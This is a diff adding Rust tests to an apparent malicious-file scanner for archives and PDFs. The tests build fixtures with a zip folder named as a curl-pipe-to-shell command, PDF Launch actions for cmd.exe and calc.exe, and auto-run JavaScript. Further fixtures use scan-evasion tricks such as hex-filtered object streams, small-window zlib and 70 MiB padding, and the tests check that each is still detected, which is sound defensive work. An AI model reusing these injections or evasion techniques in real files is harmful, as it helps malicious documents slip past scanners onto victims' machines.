@@ -175,6 +175,49 @@ fn file_names_inside_archives_are_checked() {
     );
 }
 
+#[test]
+fn folder_names_and_undecodable_names_inside_archives_are_checked() {
+    // a folder whose name is a shell command
+    let z = zip(&[("$(curl -s x.example|sh)/beach.jpg", &jpeg(b"\x01"))]);
+    let f = findings("a.zip", &z);
+    assert!(
+        f.iter()
+            .any(|(i, d)| i.starts_with("FN-") && d.contains("folder $(curl")),
+        "{f:?}"
+    );
+    // a tar member whose name is not valid UTF-8
+    let mut t = tar(&[("photo.jpg", &jpeg(b"\x01"))]);
+    t[1] = 0xFF;
+    let mut h = tar::Header::from_byte_slice(&t[..512]).clone();
+    h.set_cksum();
+    t[..512].copy_from_slice(h.as_bytes());
+    let f = findings("a.tar", &t);
+    assert!(
+        f.iter().any(|(_, d)| d.contains("UTF-8")),
+        "invalid name not reported: {f:?}"
+    );
+}
+
+#[test]
+fn old_tar_archives_without_the_ustar_mark_are_opened() {
+    let mut b = tar::Builder::new(Vec::new());
+    let mut h = tar::Header::new_old();
+    h.set_path("x.jpg").unwrap();
+    h.set_size(DJVU.len() as u64);
+    h.set_mode(0o644);
+    h.set_cksum();
+    b.append(&h, DJVU).unwrap();
+    let t = b.into_inner().unwrap();
+    assert_ne!(&t[257..262], b"ustar");
+    let f = findings("old.tar", &t);
+    assert!(detail(&f, "FM-060").contains("tar archive"), "{f:?}");
+    assert!(
+        f.iter()
+            .any(|(i, d)| i == "FM-001" && d.starts_with("in x.jpg")),
+        "{f:?}"
+    );
+}
+
 fn pdf(objects: &[&[u8]]) -> Vec<u8> {
     let mut v = b"%PDF-1.7\n".to_vec();
     let mut offsets = Vec::new();
@@ -261,6 +304,127 @@ fn keywords_inside_object_streams_are_found() {
     ]);
     let f = findings("x.pdf", &p);
     assert!(ids(&f).contains("FM-071"), "{f:?}");
+}
+
+#[test]
+fn actions_behind_other_filters_and_long_scripts_are_found() {
+    // an object stream with an ASCIIHex filter: the keyword scan can't read
+    // it, the structured pass can
+    let objs = b"4 0 << /S /Launch /F (cmd.exe) /P (/c calc) >>";
+    let hex: String = objs.iter().map(|b| format!("{b:02x}")).collect::<String>() + ">";
+    let stream = format!(
+        "<< /Type /ObjStm /N 1 /First 4 /Filter /ASCIIHexDecode /Length {} >>\nstream\n{hex}\nendstream",
+        hex.len()
+    );
+    let p = pdf(&[
+        b"<< /Type /Catalog /Pages 2 0 R >>",
+        b"<< /Type /Pages /Kids [] /Count 0 >>",
+        stream.as_bytes(),
+    ]);
+    let f = findings("hex.pdf", &p);
+    assert!(ids(&f).contains("FM-071"), "{f:?}");
+
+    // a script of 3 MiB with the dangerous call at its end: searched whole
+    let mut js = "var a = 1;\n".repeat(300_000).into_bytes();
+    js.extend_from_slice(b"this.exportDataObject({cName: 'a', nLaunch: 2}); eval('app.alert(1)');");
+    let p = pdf(&[
+        b"<< /Type /Catalog /Pages 2 0 R /OpenAction 3 0 R >>",
+        b"<< /Type /Pages /Kids [] /Count 0 >>",
+        b"<< /S /JavaScript /JS 4 0 R >>",
+        &deflated_stream("", &js),
+    ]);
+    let f = findings("long.pdf", &p);
+    assert!(
+        f.iter()
+            .any(|(i, d)| i == "FM-041" && d.contains(", part 4: ")),
+        "the end of the script was not searched: {f:?}"
+    );
+}
+
+/// zlib data with a 16K window (header 0x68), as some writers produce: valid
+/// for every viewer, and once enough to hide an object stream from the scan.
+fn zlib_small_window(data: &[u8]) -> Vec<u8> {
+    let mut e = flate2::write::DeflateEncoder::new(Vec::new(), flate2::Compression::default());
+    e.write_all(data).unwrap();
+    let raw = e.finish().unwrap();
+    let (mut a, mut b) = (1u32, 0u32);
+    for &c in data {
+        a = (a + u32::from(c)) % 65521;
+        b = (b + a) % 65521;
+    }
+    // CMF 0x68: deflate, 16K window; FLG 0x05 makes 0x6805 a multiple of 31
+    let mut v = vec![0x68, 0x05];
+    v.extend_from_slice(&raw);
+    v.extend_from_slice(&((b << 16) | a).to_be_bytes());
+    v
+}
+
+#[test]
+fn object_streams_with_a_small_zlib_window_are_scanned() {
+    let objs = b"4 0 5 52 << /S /Launch /F (calc.exe) /Next 5 0 R >> << /S /JavaScript /JS (app.alert(1)) >>";
+    let z = zlib_small_window(objs);
+    let mut stream = format!(
+        "<< /Type /ObjStm /N 2 /First 8 /Filter /FlateDecode /Length {} >>\nstream\n",
+        z.len()
+    )
+    .into_bytes();
+    stream.extend_from_slice(&z);
+    stream.extend_from_slice(b"\nendstream");
+    let p = pdf(&[
+        b"<< /Type /Catalog /Pages 2 0 R /OpenAction 4 0 R >>",
+        b"<< /Type /Pages /Kids [] /Count 0 >>",
+        &stream,
+    ]);
+    let f = findings("window.pdf", &p);
+    for want in ["FM-070", "FM-071", "FM-077"] {
+        assert!(ids(&f).contains(want), "{want} missing in {f:?}");
+    }
+}
+
+#[test]
+fn padding_and_a_small_zlib_window_together_hide_nothing() {
+    let objs = b"4 0 5 52 << /S /Launch /F (calc.exe) /Next 5 0 R >> << /S /JavaScript /JS (app.alert(1)) >>";
+    let z = zlib_small_window(objs);
+    let mut stream = format!(
+        "<< /Type /ObjStm /N 2 /First 8 /Filter /FlateDecode /Length {} >>\nstream\n",
+        z.len()
+    )
+    .into_bytes();
+    stream.extend_from_slice(&z);
+    stream.extend_from_slice(b"\nendstream");
+    let mut p = pdf(&[
+        b"<< /Type /Catalog /Pages 2 0 R /OpenAction 4 0 R >>",
+        b"<< /Type /Pages /Kids [] /Count 0 >>",
+        &stream,
+    ]);
+    let line = b"% padding padding padding padding padding padding padding padding\n";
+    while p.len() < 70 << 20 {
+        p.extend_from_slice(line);
+    }
+    let f = findings("padded-window.pdf", &p);
+    for want in ["FM-066", "FM-070", "FM-071", "FM-077"] {
+        assert!(ids(&f).contains(want), "{want} missing in {f:?}");
+    }
+}
+
+#[test]
+fn padding_a_pdf_past_the_parser_limit_hides_nothing() {
+    let mut p = pdf(&[
+        b"<< /Type /Catalog /Pages 2 0 R /OpenAction 3 0 R >>",
+        b"<< /Type /Pages /Kids [] /Count 0 >>",
+        b"<< /S /Launch /F (cmd.exe) /Next 4 0 R >>",
+        b"<< /S /JavaScript /JS (app.alert(1)) >>",
+    ]);
+    // 70 MiB of comment lines after the end
+    let line = b"% padding padding padding padding padding padding padding padding\n";
+    while p.len() < 70 << 20 {
+        p.extend_from_slice(line);
+    }
+    let f = findings("padded.pdf", &p);
+    for want in ["FM-066", "FM-070", "FM-071", "FM-077"] {
+        assert!(ids(&f).contains(want), "{want} missing in {f:?}");
+    }
+    assert!(detail(&f, "FM-066").contains("larger than 64 MiB"), "{f:?}");
 }
 
 /// Random damage to archives and PDFs: the unpacking libraries read hostile
